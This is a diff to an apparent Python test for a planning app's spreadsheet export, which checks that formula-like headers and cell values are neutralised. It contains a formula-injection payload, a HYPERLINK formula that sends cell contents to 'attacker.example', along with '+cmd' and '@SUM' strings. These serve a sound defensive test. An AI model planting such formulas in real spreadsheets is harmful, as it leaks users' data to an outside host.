@@ -306,8 +306,9 @@ def test_export_neutralises_formula_headers(env):
     payload = '=HYPERLINK("https://attacker.example/x?d="&B2&C2,"Open roster")'
     emp = [{"BRID": "B1", "Role": "Agent", payload: "x"}, {"BRID": "B2", "Role": "Agent", " =1+1": "late column"}]
     assert c.post("/api/planning/plan/table", headers=ALICE, json={"plan_id": pid, "name": "emp", "rows": emp}).status_code == 200
-    assert c.post("/api/planning/plan/table", headers=ALICE, json={"plan_id": pid, "name": "notes",
-                                                                   "rows": [{"@SUM(A1)": "n", "text": "+cmd"}]}).status_code == 200
+    # Notes are append-only with fixed columns since RA6-2; their text is still neutralised.
+    assert c.post("/api/planning/plan/table/append", headers=ALICE, json={"plan_id": pid, "name": "notes",
+                                                                          "row": {"note": "+cmd"}}).status_code == 200
     for who in (ALICE, BOB):
         wb = load_workbook(io.BytesIO(c.post("/api/planning/plan/export", headers=who, json={"plan_id": pid}).content))
         for name in ("EMP", "NOTES"):
